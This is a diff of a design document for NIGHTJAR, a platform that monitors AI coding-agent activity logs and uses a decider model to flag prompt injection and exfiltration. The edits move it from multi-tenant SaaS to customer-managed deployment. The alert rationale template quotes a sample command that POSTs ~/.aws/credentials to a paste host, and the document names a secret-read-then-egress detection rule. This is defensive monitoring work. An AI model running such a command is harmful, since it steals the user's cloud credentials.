@@ -4,7 +4,7 @@ Dec 17, 2026 · @Jayanth Kumar
 
 ## Product overview
 
-The product (working name **NIGHTJAR; final name to be chosen, see Naming**) is a SaaS-or-self-hosted security platform that collects AI agent activity logs from endpoints and servers, streams them to a cloud backend, and uses a guardian/decider model to flag, explain and triage anomalous agent behaviour in near real time. A second path pulls historical logs from the customer’s Microsoft Sentinel workspace in batches and runs the same decider over them.
+The product (working name **NIGHTJAR; final name to be chosen, see Naming**) is a customer-managed security platform deployed on the customer’s own infrastructure (Kubernetes or single-host Docker Compose). It collects AI agent activity logs from endpoints and servers, streams them to the customer’s backend, and uses a guardian/decider model to flag, explain and triage anomalous agent behaviour in near real time. A second path pulls historical logs from the customer’s Microsoft Sentinel workspace in batches and runs the same decider over them.
 
 ### Problem
 
@@ -18,8 +18,8 @@ The product (working name **NIGHTJAR; final name to be chosen, see Naming**) is 
 | --- | --- | --- |
 | SOC analyst | Triage alerts, read the evidence and the model’s reasoning, close or escalate | Console: Alerts and Investigations |
 | Security engineer / detection owner | Tune policies, thresholds, suppressions; connect Microsoft Sentinel | Console: Policies, Sentinel and jobs |
-| IT admin / MSP technician | Roll out and update collectors across fleets with RMM tools; see fleet health | Console: Fleet; installer scripts |
-| Tenant admin | Users, roles, SSO, API keys, retention, billing | Console: Settings |
+| IT admin | Roll out and update collectors across fleets with RMM/MDM tools; see fleet health | Console: Fleet; installer scripts |
+| Platform admin | Users, roles, SSO, API keys, retention, deployment settings | Console: Settings |
 
 ### Goals for v1
 
@@ -27,8 +27,8 @@ The product (working name **NIGHTJAR; final name to be chosen, see Naming**) is 
 2. Score every agent log event with the decider model and raise an alert within 60 seconds of the event on the host (p95).
 3. Auto-investigate each alert: gather surrounding events, run a deeper decider pass, and produce a verdict, severity and plain-language rationale.
 4. Read logs from Microsoft Sentinel (the only SIEM in scope), run scheduled batch analysis over them, and write alerts back into Sentinel.
-5. Ship a multi-tenant admin and monitoring console with RBAC, SSO and audit logging.
-6. Deploy the backend as containers on Kubernetes (cloud) with a single-node Docker Compose option for pilots.
+5. Ship an admin and monitoring console with RBAC, SSO and audit logging.
+6. Deploy the backend as customer-managed containers on Kubernetes (cloud or on-premises) with a single-node Docker Compose option for pilots.
 
 ### Non-goals for v1
 
@@ -42,7 +42,7 @@ The product (working name **NIGHTJAR; final name to be chosen, see Naming**) is 
 | Metric | v1 target |
 | --- | --- |
 | Event-to-alert latency (stream path), p95 | under 60 s |
-| Sustained stream ingest per tenant | 5,000 events/s |
+| Sustained stream ingest per deployment | 5,000 events/s |
 | Batch throughput (Sentinel path) | 50 million events per 24 h per worker pool |
 | Collector CPU on host, steady state | under 2% of one core |
 | Collector memory, steady state | under 80 MB |
@@ -146,7 +146,7 @@ The full mode below is the default because it is what makes RMM rollout one comm
 
 ### Responsibilities of njagent
 
-1. **Enrol** the device with a tenant enrolment token and store its device credential.
+1. **Enrol** the device with an enrolment token and store its device credential.
 2. **Pull config** from the backend every 5 minutes: target agents, content mode, emit mode, Numbat version, rules bundle, enforcement flag.
 3. **Inventory** agents per user: run `numbat agents --all --format json` in each logged-in user’s context every 6 hours and post the result.
 4. **Install hooks** for the approved agents found on the host. Use `--managed` for Claude Code, Codex, Cursor, Copilot CLI, Gemini CLI, Windsurf, Qwen Code and Auggie; user scope (run as that user) for the rest. Rerun install after any Numbat upgrade or config change.
@@ -179,7 +179,7 @@ NUMBAT_HTTP_HMAC_KEY=<device secret> numbat ship \
 
 - `<user_ref>` is a salted hash of the OS username so the URL carries no personal data. The backend maps it back via the inventory post.
 - Never combine `--output http` with `ship`; Numbat would send every record twice.
-- `--content full` is a tenant opt-in that the console warns about. `--content raw` is never offered.
+- `--content full` is a policy opt-in that the console warns about. `--content raw` is never offered.
 - Enforcement (`--enforce` with a rules directory) stays off in v1. The config field exists so v2 can turn it on per policy.
 
 ### File layout
@@ -197,7 +197,7 @@ Binaries and config are admin-owned and read-only to users. Numbat’s own docs 
 
 ### Enrolment
 
-1. The tenant admin creates an enrolment token in the console (scope: tenant and optional device group; expiry; max uses).
+1. An admin creates an enrolment token in the console (scope: optional device group; expiry; max uses).
 2. The installer receives `SERVER_URL` and `ENROLL_TOKEN` as parameters.
 3. `njagent` calls `POST /v1/agent/enroll` with the token, hostname, OS, arch, OS serial or machine GUID, and its version.
 4. The backend returns `device_id`, a 256-bit `device_secret`, the ingest URL and initial config. The token’s use count increments.
@@ -223,7 +223,7 @@ Ship a tested recipe for each tool below in `deploy/rmm/` with a README, screens
 | Tool | Method | Detection / success check |
 | --- | --- | --- |
 | Microsoft Intune | Win32 app (`.intunewin` wrapping the MSI); macOS PKG app plus config profile | Registry `HKLM\SOFTWARE\Nightjar\Version` ≥ target |
-| NinjaOne | Script library: `install.ps1` / `install.sh` with tenant token as a secure custom field | Exit code 0 and service running |
+| NinjaOne | Script library: `install.ps1` / `install.sh` with enrolment token as a secure custom field | Exit code 0 and service running |
 | ConnectWise Automate / ScreenConnect | Script with MSI deploy; token in an EDF | Same |
 | Datto RMM | Component with input variables `SERVER_URL`, `ENROLL_TOKEN` | Same |
 | Kaseya VSA / N-able N-central | Agent procedure / automation policy running the bootstrap script | Same |
@@ -245,7 +245,7 @@ Bootstrap script contract (both OSes):
 | 20 | Unsupported OS or arch |
 | 30 | Download or signature check failed |
 | 40 | Package install failed |
-| 50 | Enrolment rejected (token expired, exhausted or wrong tenant) |
+| 50 | Enrolment rejected (token expired, exhausted or revoked) |
 | 60 | Backend unreachable (proxy, DNS, TLS) |
 
 ### Upgrades
@@ -257,7 +257,7 @@ Bootstrap script contract (both OSes):
 ### Endpoint budget
 
 - `njagent` idle: under 30 MB RAM and 0.5% CPU. Each `ship`: under 40 MB.
-- Record files: 8 × 100 MB rotation per user, sized for a 24 h outage at roughly 9 KB/s of records. The tenant can change both values.
+- Record files: 8 × 100 MB rotation per user, sized for a 24 h outage at roughly 9 KB/s of records. Admins can change both values in policy.
 - Proxy support: honour `HTTPS_PROXY` and the OS proxy; allow a custom CA bundle path.
 
 ## Ingestion API and streaming pipeline
@@ -273,9 +273,9 @@ The ingest gateway accepts Numbat’s `ship` wire format unchanged, writes every
 | Transport | TLS 1.2+ only. HTTP/1.1 and HTTP/2. No redirects (Numbat does not follow them). |
 | Auth | `hmac-sha256`: look up the device secret by `device_id`; compute HMAC over `<X-Numbat-Timestamp>.<raw body as received>` (compressed bytes when gzipped); compare in constant time with `X-Numbat-Signature` minus its `sha256=` prefix. `bearer` (lite mode): token hash lookup. |
 | Freshness | Reject timestamps more than 300 s from server time (401). Keep a 10-minute replay cache of `(device_id, timestamp, signature)` in Redis; a repeat is answered 200 without re-ingesting. |
-| Device state | Unknown device 401; revoked device 403; tenant suspended 403. |
+| Device state | Unknown device 401; revoked device 403. |
 | Size | Compressed body up to 4 MiB; decompressed up to 8 MiB (zip-bomb guard). Over either limit: 413 with nothing ingested, so `ship` splits and retries. |
-| Rate | Per-tenant token bucket from the plan (default 5,000 records/s, burst 20,000). Over limit: 429 with `Retry-After`. |
+| Rate | Deployment-wide token bucket (configurable, default 5,000 records/s, burst 20,000) plus optional per-device rate cap to contain runaway endpoints. Over limit: 429 with `Retry-After`. |
 | Parse | Split on `\n`; each line must be a JSON object with `schema_version` and `record_type`. Validate against the matching Numbat JSON Schema (ship 0.4.0 and 0.5.0 validators; unknown versions go to the DLQ, not rejected). |
 | Bad lines | Never fail the whole request for a bad line, or `ship` will retry it forever. Send bad lines to `dlq.ingest` with the reason, count them, and still answer 200. |
 | Commit | Produce all good lines to `raw.numbat` with `acks=all` and idempotent producer. Answer 200 only after every produce is acknowledged; on any Kafka error answer 503 so `ship` replays the whole batch. |
@@ -293,14 +293,13 @@ Every Kafka message is an envelope around the untouched Numbat line:
 {
   "envelope_version": 1,
   "ingest_id": "01JF6Z8Q4M2D3K9V7T1R5B8N0C",
-  "tenant_id": "t_7f3a",
   "device_id": "d_19c2",
   "user_ref": "u_5e01",
   "received_at": "2026-12-17T18:04:11.231Z",
   "source": "numbat",
   "schema_version": "0.5.0",
   "record_type": "event",
-  "dedupe_key": "t_7f3a:d_19c2:event:evt_01",
+  "dedupe_key": "d_19c2:event:evt_01",
   "record": { "...": "the original Numbat record, byte-identical" }
 }
 ```
@@ -311,12 +310,12 @@ Every Kafka message is an envelope around the untouched Numbat line:
 
 | Topic | Key | Producer | Consumers | Retention |
 | --- | --- | --- | --- | --- |
-| `raw.numbat` | `tenant_id:device_id` | ingest gateway | normalizer | 7 days |
-| `raw.sentinel` | `tenant_id:connector_id` | Sentinel batch workers | normalizer | 3 days |
-| `events.normalized` | `tenant_id:session_key` | normalizer | screening workers, ClickHouse writer | 3 days |
-| `signals` | `tenant_id:session_key` | screening workers, normalizer (Numbat findings) | correlator | 7 days |
-| `investigations.requests` | `tenant_id:session_key` | correlator | investigation workers | 3 days |
-| `alerts` | `tenant_id` | investigation workers | alert service, notifier, Sentinel writeback | 7 days |
+| `raw.numbat` | `device_id` | ingest gateway | normalizer | 7 days |
+| `raw.sentinel` | `connector_id` | Sentinel batch workers | normalizer | 3 days |
+| `events.normalized` | `session_key` | normalizer | screening workers, ClickHouse writer | 3 days |
+| `signals` | `session_key` | screening workers, normalizer (Numbat findings) | correlator | 7 days |
+| `investigations.requests` | `session_key` | correlator | investigation workers | 3 days |
+| `alerts` | `session_key` | investigation workers | alert service, notifier, Sentinel writeback | 7 days |
 | `dlq.*` | as source | any | DLQ viewer in console | 14 days |
 
 Keying by session means all events of one agent session land on the same partition in order, which the session packing and correlator rely on. `session_key` is `device_id:session_id`, or `device_id:run_id` when a record has no session.
@@ -327,7 +326,7 @@ The normalizer consumes `raw.numbat` and `raw.sentinel` and produces one interna
 
 1. **Dedupe**: `SET dedupe_key NX EX 604800` in Redis; drop on hit. ClickHouse `ReplacingMergeTree` is the second line of defence.
 2. **Map** Numbat fields to `AgentEvent` (table below). Keep the original record in `raw` for evidence.
-3. **Enrich** from a cached Postgres lookup: device name, device group, OS user display name (if the tenant allows it), tenant policy version.
+3. **Enrich** from a cached Postgres lookup: device name, device group, OS user display name (if policy allows it), policy version.
 4. **Route**: events go to `events.normalized`; Numbat `finding` records go to both `events.normalized` (for the timeline) and `signals` (as a high-confidence signal with `origin: numbat_rule`); `indicator` records upsert the `indicators` table; `diagnostic` and `scan_summary` update device health.
 5. **Write** to ClickHouse in batches of up to 10,000 rows or 1 s, whichever comes first.
 
@@ -335,7 +334,7 @@ The normalizer consumes `raw.numbat` and `raw.sentinel` and produces one interna
 | --- | --- | --- |
 | `event_id` | `event_id` / `finding_id` |  |
 | `ts` | `timestamp`, else `received_at` |  |
-| `tenant_id`, `device_id`, `user_ref` | envelope |  |
+| `device_id`, `user_ref` | envelope |  |
 | `agent` | `source_agent` | 29-value enum, plus `unknown` |
 | `capture` | `source_type` | `hook`, `otel`, `artifact` |
 | `kind` | `event_type` | e.g. `command.exec`, `file.write`, `tool.call`, `network.indicator` |
@@ -344,7 +343,7 @@ The normalizer consumes `raw.numbat` and `raw.sentinel` and produces one interna
 | `target` | `command`, `file_path`, `url` or `tool_name` | first present, by kind |
 | `mcp_server`, `mcp_tool` | same |  |
 | `decision`, `approval_*`, `exit_code` | same |  |
-| `model`, `model_provider`, `project_path` | same | `project_path` is optional by tenant policy |
+| `model`, `model_provider`, `project_path` | same | `project_path` is optional by policy |
 | `text` | `content_preview`, or `content` when full mode | the field Decider reads |
 | `tool_input`, `tool_result` | same | full mode only, truncated to 8 KB for Decider |
 | `numbat_rule_id`, `severity` | findings only |  |
@@ -365,11 +364,11 @@ Guardian 1 Decider runs in two tiers. **Screen** asks Guardian a fixed set of qu
 A small Go service at `http://decider-gateway/v1/decisions` that speaks the Decisions API format. Gleaner's `decider.endpoint` points at it.
 
 - Holds the Perplexity API key; workers get only an internal token (`decider.env_var: NJ_DECIDER_TOKEN`).
-- Routes by `model`: `guardian-1-decider` and `pplx-decider-v1.3` (fallback) to the hosted Decisions API. Per tenant policy it can fail over from Guardian to Decider v1.3 during an outage, and the fallback can later move to a self-hosted backend without touching workers.
+- Routes by `model`: `guardian-1-decider` and `pplx-decider-v1.3` (fallback) to the hosted Decisions API. By deployment policy it can fail over from Guardian to Decider v1.3 during an outage, and the fallback can later move to a self-hosted backend without touching workers.
 - Enforces a global request budget and per-model concurrency; returns 429 with `Retry-After` when over budget so Gleaner backs off.
 - Opens a circuit breaker after 20 consecutive upstream failures; while open it answers 503 immediately.
 - Validates every response (model name, answer keys, probabilities sum to 1 within 0.01) and logs `usage` tokens per request to Prometheus.
-- Never logs request content. A tenant flagged zero-retention is routed only to a zero-retention upstream configuration.
+- Never logs request content. When deployment `zero_retention` is enabled, requests are routed only to a zero-retention upstream configuration.
 
 ### Tier 1: Screen (every event, line by line)
 
@@ -403,21 +402,21 @@ Projected line written to Gleaner (one per event, no IDs in the judged fields):
 
 Design rules for the screen task:
 
-- `policy` is `true`: Gleaner returns every scored event, and tenant thresholds are applied downstream. Admins can then change thresholds and simulate them in the console without touching Git.
+- `policy` is `true`: Gleaner returns every scored event, and configured thresholds are applied downstream. Admins can then change thresholds and simulate them in the console without touching Git.
 - `plan.content` excludes IDs, timestamps and hostnames. Identical actions then produce identical requests, which Gleaner sends once and caches, cutting model calls for repetitive commands such as `git status`.
 - `plan.source` is `/event_id` so each case maps back to its event.
 - Question wording lives in Git; any change is a reviewed commit with an eval run (see Testing).
-- Pre-filter before Gleaner: skip `session.start`, `session.end` and `message.reasoning` unless tenant policy opts in; skip events whose kind/target pair is on the tenant allowlist.
+- Pre-filter before Gleaner: skip `session.start`, `session.end` and `message.reasoning` unless policy opts in; skip events whose kind/target pair is on the allowlist.
 
 Screen worker loop:
 
 1. Consume a batch from `events.normalized`; apply pre-filters; write projected lines to Gleaner's stdin.
 2. Track each `event_id` in an in-flight map with its Kafka offset.
 3. For each case on stdout, parse `decision.answers`, compute `screen_score = max(risk.score / 4, injection.noul, exfil.noul)`, write a row to ClickHouse `decider_scores`, and remove the event from in-flight.
-4. If `screen_score` is at or above the tenant's `screen_threshold` (default 0.6), or category is not `benign` with confidence at least 0.7, publish a `signal` to `signals`.
+4. If `screen_score` is at or above the policy's `screen_threshold` (default 0.6), or category is not `benign` with confidence at least 0.7, publish a `signal` to `signals`.
 5. Commit the Kafka offset up to the lowest offset still in flight.
 6. If Gleaner exits (it fails the task after 4 failed tries), restart it with exponential backoff; uncommitted events replay from Kafka. Surface `decider_degraded` on the status page; Numbat rule findings keep alerting meanwhile.
-7. Attribute `usage` tokens from each case to the event's tenant for metering.
+7. Record `usage` tokens from each case in `usage_daily` for spend tracking and budget alerts.
 
 ### Correlator
 
@@ -435,7 +434,7 @@ The investigation worker pulls the session window from ClickHouse: up to 200 eve
 Key `investigate/task.json` settings:
 
 - `decider.model`: `guardian-1-decider`, `decider.input_token_limit`: 32768 (confirm Guardian’s context limit in its model card).
-- `packing`: `{"unit": "session", "group_by": "/session_key", "order_by": "/ts", "separate": true}`, so one request holds one session and never mixes tenants.
+- `packing`: `{"unit": "session", "group_by": "/session_key", "order_by": "/ts", "separate": true}`, so one request holds one session and never mixes unrelated sessions.
 - `compact: true`, `plan.content` adding `ts`, `actor`, `exit_code` and `is_trigger` to the screen fields.
 - `policy: true`.
 
@@ -466,7 +465,7 @@ Rationale template (rendered in the console and in notifications):
 
 > Decider rated this session **High** (malicious 0.91, injected 0.12, aligned 0.08). Most serious behaviour: **exfiltration** (0.88). Triggering actions: `command.exec` `curl -s -X POST https://paste.example/api -d @~/.aws/credentials` at 14:02:11 by claude-code on LAPTOP-7F3 (alice). Numbat rule `chain.secret_read_then_egress` (high) also matched.
 
-An optional "Summarise with LLM" button (tenant opt-in, v1.1) can send the same evidence to a generative model for a narrative; it is labelled as AI-generated and never changes the verdict.
+An optional "Summarise with LLM" button (deployment opt-in, v1.1) can send the same evidence to a generative model for a narrative; it is labelled as AI-generated and never changes the verdict.
 
 ### Latency budget (stream path)
 
@@ -499,9 +498,8 @@ Verify current Query API limits (rows and bytes per response, request rate, time
 
 ### Access and onboarding
 
-- One multi-tenant Entra ID application owned by NIGHTJAR. A customer admin grants it via the admin-consent URL from the console’s Sentinel wizard. MSPs can use Azure Lighthouse delegations to cover many customer workspaces.
+- Customer-owned authentication inside the customer’s own Entra ID tenant: either a single-tenant Entra ID app registration (client credentials with certificate preferred, or secret, stored with envelope encryption) or an Azure Managed Identity when NIGHTJAR runs on Azure.
 - Least-privilege roles, assigned by the customer: **Log Analytics Reader** on the workspace (Query mode); **Storage Blob Data Reader** on the export container (Export mode); **Azure Event Hubs Data Receiver** (Stream mode); **Monitoring Metrics Publisher** on the data collection rule (alert writeback only).
-- Auth is client credentials with a certificate (preferred) or secret, stored with envelope encryption. Self-hosted installs can use their own app registration.
 - The wizard ships a Bicep/ARM template that creates, in the customer subscription: the export rule and storage container (optional), the custom tables `Nightjar_Alerts_CL` and `Nightjar_Signals_CL`, a data collection endpoint and rule for writeback, and the role assignments.
 - The wizard’s **Test** step runs `print now()`, lists accessible tables with row counts for the last 24 h, and samples 20 rows from each selected table.
 
@@ -537,14 +535,14 @@ A batch job is a row in PostgreSQL plus a queue of chunk tasks (River, a Postgre
 | `task_profile` | `agent_screen` (same questions as stream Screen), `generic_anomaly`, or `custom` (admin-written questions) |
 | `packing` | `line`, `batch`, or `session` with a `group_by` field such as `DeviceName` or `AccountName` |
 | `reduction` | `exact_dedupe` and `templates` on by default; `sample_per_template` (default 3); `rare_template_max` (default 20) |
-| `decider_mode` | `sync` (Gleaner concurrency against the gateway) or `batch_api` (Perplexity Batch API, 24 h window; refused for zero-retention tenants) |
+| `decider_mode` | `sync` (Gleaner concurrency against the gateway) or `batch_api` (Perplexity Batch API, 24 h window; refused when deployment `zero_retention` is enabled) |
 | `budget` | Max tokens and spend; the job pauses when reached |
 | `outputs` | Signals into the correlator, alerts, writeback to Sentinel, downloadable report |
 
 ### Batch pipeline
 
 1. **Plan**: split the window into chunks sized to Query API limits, or one chunk per hourly export folder; save chunk rows as `pending`.
-2. **Fetch**: stream rows through the mapping into `batch/<tenant>/<job>/<chunk>.ndjson.zst` in object storage; record row counts.
+2. **Fetch**: stream rows through the mapping into `batch/<job>/<chunk>.ndjson.zst` in object storage; record row counts.
 3. **Reduce**: drop exact duplicates of the judged fields. Mine log templates with a Drain-style parser (numbers, GUIDs, paths and IPs become tokens). Keep every line from templates seen fewer than `rare_template_max` times in the window, plus `sample_per_template` lines from each common template.
 4. **Estimate**: count tokens with the tokenizer; compute requests and spend. Above the job budget, stop at `awaiting_approval` and notify the job owner.
 5. **Score**: run `gleaner` with `input` set to the reduced file and the profile’s task. In `batch_api` mode use `decider.batch` with `mode: "resume"` and poll from a scheduled task, so no worker blocks for 24 h.
@@ -563,7 +561,7 @@ Throughput target: 50 million rows per 24 h per pool of 8 batch workers. At a 20
 | `category` | choice | authentication, privilege, execution, network, data\_access, configuration\_change, error\_or\_failure, other |
 | `failure` | noul | Does this entry record an action that failed or was denied? |
 
-Custom profiles let a detection engineer write up to 8 questions and a policy, using the same three question types. They are stored as Git commits in the tenant’s policy repository (see Data model), which matches Gleaner’s committed-task rule.
+Custom profiles let a detection engineer write up to 8 questions and a policy, using the same three question types. They are stored as Git commits in the deployment’s policy repository (see Data model), which matches Gleaner’s committed-task rule.
 
 ### Writeback to Sentinel and notifications
 
@@ -573,75 +571,74 @@ Custom profiles let a detection engineer write up to 8 questions and a policy, u
 
 ## Data model and storage
 
-Four stores, each for one job: PostgreSQL for the control plane and case management, ClickHouse for high-volume telemetry and scores, object storage for raw archives and evidence, and Redis for short-lived state. Every row in every store carries `tenant_id` as its first key.
+Four stores, each for one job: PostgreSQL for the control plane and case management, ClickHouse for high-volume telemetry and scores, object storage for raw archives and evidence, and Redis for short-lived state. Each deployment owns dedicated instances of all four stores.
 
 | Store | Holds | Why |
 | --- | --- | --- |
-| PostgreSQL 16 | Tenants, users, devices, policies, connectors, jobs, investigations, alerts, audit log | Transactions, row-level security, relational queries for the console |
-| ClickHouse 24+ | `agent_events`, `decider_scores`, `signals`, `device_health`, `usage` | Billions of rows, fast time-range and aggregate queries, TTL retention |
+| PostgreSQL 16 | Deployment settings, users, devices, policies, connectors, jobs, investigations, alerts, audit log | Transactions, relational integrity, append-only audit grants, console queries |
+| ClickHouse 24+ | `agent_events`, `decider_scores`, `signals`, `device_health`, `indicators` | Billions of rows, fast time-range and aggregate queries, TTL retention |
 | Object storage (S3 / GCS / Azure Blob / MinIO) | Raw Kafka archive, batch chunks, Gleaner case files, evidence bundles, reports, release artifacts | Cheap, durable, lifecycle rules |
 | Redis 7 | Dedupe keys, replay cache, rate-limit buckets, correlator session state, config cache | Sub-millisecond, TTL-based |
-| Git (policy repository) | Tenant custom Gleaner tasks | Gleaner requires committed tasks; Git gives review history and rollback |
+| Git (policy repository) | Custom Gleaner tasks | Gleaner requires committed tasks; Git gives review history and rollback |
 
 ### PostgreSQL tables (core columns)
 
 | Table | Key columns |
 | --- | --- |
-| `tenants` | `id`, `name`, `plan`, `region`, `status`, `zero_retention`, `retention_days`, `created_at` |
-| `users` | `id`, `email`, `name`, `idp_subject`, `last_login_at` |
-| `memberships` | `tenant_id`, `user_id`, `role` (`owner`, `admin`, `analyst`, `fleet_operator`, `read_only`) |
-| `api_keys` | `id`, `tenant_id`, `name`, `hash`, `scopes[]`, `expires_at`, `last_used_at` |
-| `sso_configs` | `tenant_id`, `protocol` (OIDC, SAML), `issuer`, `client_id`, `secret_ref`, `domain_allowlist[]` |
-| `device_groups` | `id`, `tenant_id`, `name`, `policy_id`, `release_channel` |
-| `enrollment_tokens` | `id`, `tenant_id`, `group_id`, `hash`, `max_uses`, `uses`, `expires_at`, `revoked_at` |
-| `devices` | `id`, `tenant_id`, `group_id`, `hostname`, `os`, `arch`, `machine_ref`, `mode` (full, lite), `secret_hash`, `secret_rotated_at`, `agent_version`, `numbat_version`, `last_seen_at`, `health` (ok, degraded, stale, offline), `revoked_at` |
+| `deployment_settings` | `id` (singleton `'default'`), `org_name`, `zero_retention`, `retention_days`, `created_at`, `updated_at` |
+| `users` | `id`, `email`, `name`, `idp_subject`, `role` (`owner`, `admin`, `analyst`, `fleet_operator`, `read_only`), `last_login_at` |
+| `api_keys` | `id`, `name`, `hash`, `scopes[]`, `expires_at`, `last_used_at` |
+| `sso_configs` | `protocol` (OIDC, SAML), `issuer`, `client_id`, `secret_ref`, `domain_allowlist[]` |
+| `device_groups` | `id`, `name`, `policy_id`, `release_channel` |
+| `enrollment_tokens` | `id`, `group_id`, `hash`, `max_uses`, `uses`, `expires_at`, `revoked_at` |
+| `devices` | `id`, `group_id`, `hostname`, `os`, `arch`, `machine_ref`, `mode` (full, lite), `secret_hash`, `secret_rotated_at`, `agent_version`, `numbat_version`, `last_seen_at`, `health` (ok, degraded, stale, offline), `revoked_at` |
 | `device_users` | `device_id`, `user_ref`, `display_name` (nullable by policy), `agents[]` from inventory |
-| `policies` | `id`, `tenant_id`, `version`, `json` (agents, emit, content mode, thresholds, prefilters, allowlists), `updated_by` |
-| `connectors` | `id`, `tenant_id`, `type`, `config_json`, `secret_ref`, `mapping_json`, `status`, `last_error` |
+| `policies` | `id`, `version`, `json` (agents, emit, content mode, thresholds, prefilters, allowlists), `updated_by` |
+| `connectors` | `id`, `type`, `config_json`, `secret_ref`, `mapping_json`, `status`, `last_error` |
 | `connector_cursors` | `connector_id`, `query_hash`, `cursor_json`, `updated_at` |
-| `batch_jobs` | `id`, `tenant_id`, `connector_id`, `query`, `window`, `schedule`, `task_profile`, `packing`, `reduction`, `mode`, `budget`, `status`, `stats_json` |
+| `batch_jobs` | `id`, `connector_id`, `query`, `window`, `schedule`, `task_profile`, `packing`, `reduction`, `mode`, `budget`, `status`, `stats_json` |
 | `batch_chunks` | `id`, `job_id`, `window`, `status`, `rows_read`, `rows_judged`, `tokens`, `object_key`, `attempts`, `error` |
-| `investigations` | `id`, `tenant_id`, `session_key`, `device_id`, `user_ref`, `origin` (stream, batch), `trigger_event_ids[]`, `answers_json`, `verdict`, `status`, `created_at`, `updated_at` |
-| `alerts` | `id`, `tenant_id`, `investigation_id`, `title`, `severity`, `verdict`, `confidence`, `tactic`, `status`, `disposition`, `assignee_id`, `rationale`, `first_event_at`, `last_event_at`, `dedupe_key` |
+| `investigations` | `id`, `session_key`, `device_id`, `user_ref`, `origin` (stream, batch), `trigger_event_ids[]`, `answers_json`, `verdict`, `status`, `created_at`, `updated_at` |
+| `alerts` | `id`, `investigation_id`, `title`, `severity`, `verdict`, `confidence`, `tactic`, `status`, `disposition`, `assignee_id`, `rationale`, `first_event_at`, `last_event_at`, `dedupe_key` |
 | `alert_activity` | `alert_id`, `at`, `actor`, `type` (status, comment, assign, re-investigate, ticket), `body` |
-| `suppressions` | `id`, `tenant_id`, `scope` (device, group, agent, user), `match_json` (kind, target pattern, category), `reason`, `expires_at`, `created_by` |
-| `notification_channels` | `id`, `tenant_id`, `type`, `config_json`, `secret_ref`, `min_severity` |
+| `suppressions` | `id`, `scope` (device, group, agent, user), `match_json` (kind, target pattern, category), `reason`, `expires_at`, `created_by` |
+| `notification_channels` | `id`, `type`, `config_json`, `secret_ref`, `min_severity` |
 | `releases` | `version`, `channel`, `platform`, `arch`, `url`, `sha256`, `signature`, `rollout_percent` |
-| `audit_log` | `id`, `tenant_id`, `at`, `actor_type`, `actor_id`, `action`, `target`, `before_json`, `after_json`, `ip`, `user_agent` (append-only) |
-| `usage_daily` | `tenant_id`, `day`, `events`, `screen_requests`, `investigate_requests`, `input_tokens`, `output_tokens`, `batch_rows` |
+| `audit_log` | `id`, `at`, `actor_type`, `actor_id`, `action`, `target`, `before_json`, `after_json`, `ip`, `user_agent` (append-only) |
+| `usage_daily` | `day`, `events`, `screen_requests`, `investigate_requests`, `input_tokens`, `output_tokens`, `batch_rows` |
 
 Alert statuses: `new`, `acknowledged`, `in_progress`, `resolved`, `suppressed`. Dispositions on resolve: `true_positive`, `false_positive`, `benign_expected`, `duplicate`. Dispositions feed the evaluation set (see Testing).
 
-Use PostgreSQL row-level security with `SET app.tenant_id` per request as a second guard behind the API’s own tenant scoping. Migrations are numbered SQL files run by `goose`.
+Application connections use the non-owner `nightjar_app` role with least-privilege DML grants (`SELECT` and `INSERT` only on `audit_log`, enforcing append-only immutability). Migrations are numbered SQL files run by `goose`.
 
 ### ClickHouse tables
 
 | Table | Engine and keys | Main columns | TTL |
 | --- | --- | --- | --- |
-| `agent_events` | `ReplacingMergeTree(received_at)`, partition by `toYYYYMM(ts)`, order by `(tenant_id, device_id, session_key, ts, event_id)` | All `AgentEvent` fields plus `raw` (String, ZSTD) | `expire_at` per tenant retention (default 90 days) |
-| `decider_scores` | `MergeTree`, order by `(tenant_id, ts, event_id)` | `event_id`, `origin` (stream, batch), `tier`, `model`, `answers` (JSON), `screen_score`, `inferred`, `input_tokens`, `output_tokens` | 180 days |
-| `signals` | `MergeTree`, order by `(tenant_id, session_key, ts)` | `signal_id`, `event_id`, `source` (decider, numbat\_rule, batch), `score`, `category`, `severity` | 180 days |
-| `device_health` | `MergeTree`, order by `(tenant_id, device_id, ts)` | heartbeat payload, ship lag, hook status per agent | 30 days |
-| `indicators` | `ReplacingMergeTree(count)`, order by `(tenant_id, type, value)` | `count`, `first_seen`, `last_seen`, `sample_event_id` | 365 days |
+| `agent_events` | `ReplacingMergeTree(received_at)`, partition by `toYYYYMM(ts)`, order by `(device_id, session_key, ts, event_id)` | All `AgentEvent` fields plus `raw` (String, ZSTD) | `expire_at` per deployment retention (default 90 days) |
+| `decider_scores` | `MergeTree`, order by `(ts, event_id)` | `event_id`, `origin` (stream, batch), `tier`, `model`, `answers` (JSON), `screen_score`, `inferred`, `input_tokens`, `output_tokens` | 180 days |
+| `signals` | `MergeTree`, order by `(session_key, ts)` | `signal_id`, `event_id`, `source` (decider, numbat\_rule, batch), `score`, `category`, `severity` | 180 days |
+| `device_health` | `MergeTree`, order by `(device_id, ts)` | heartbeat payload, ship lag, hook status per agent | 30 days |
+| `indicators` | `ReplacingMergeTree(count)`, order by `(type, value)` | `count`, `first_seen`, `last_seen`, `sample_event_id` | 365 days |
 
 ### Object storage layout
 
 ```text
-s3://nj-<env>-<region>/
-  archive/raw/tenant=<id>/date=<yyyy-mm-dd>/hour=<hh>/<ingest_id>.ndjson.zst   # Kafka raw.numbat archive (Kafka Connect S3 sink)
-  batch/<tenant>/<job>/<chunk>.ndjson.zst                                      # fetched Sentinel chunk
-  batch/<tenant>/<job>/<chunk>.reduced.ndjson                                  # Gleaner input
-  batch/<tenant>/<job>/<chunk>.cases.ndjson                                    # Gleaner output
-  evidence/<tenant>/<alert>/bundle.zip                                         # events, answers, rationale, SHA-256 manifest
-  reports/<tenant>/<job>/report.csv
+s3://nj-<env>/
+  archive/raw/date=<yyyy-mm-dd>/hour=<hh>/<ingest_id>.ndjson.zst   # Kafka raw.numbat archive (Kafka Connect S3 sink)
+  batch/<job>/<chunk>.ndjson.zst                                   # fetched Sentinel chunk
+  batch/<job>/<chunk>.reduced.ndjson                               # Gleaner input
+  batch/<job>/<chunk>.cases.ndjson                                 # Gleaner output
+  evidence/<alert>/bundle.zip                                      # events, answers, rationale, SHA-256 manifest
+  reports/<job>/report.csv
   releases/<channel>/<version>/<platform>-<arch>/...
 ```
 
-Raw archive retention follows the tenant setting (default 30 days); evidence bundles are kept for the life of the alert plus the retention period. Encrypt every bucket with KMS; block public access.
+Raw archive retention follows the deployment retention setting (default 30 days); evidence bundles are kept for the life of the alert plus the retention period. Encrypt every bucket with KMS; block public access.
 
 ### Policy repository
 
-- One bare Git repository per region, served only inside the cluster, with a directory per tenant: `tenants/<id>/.gleaner/<task>/task.json`.
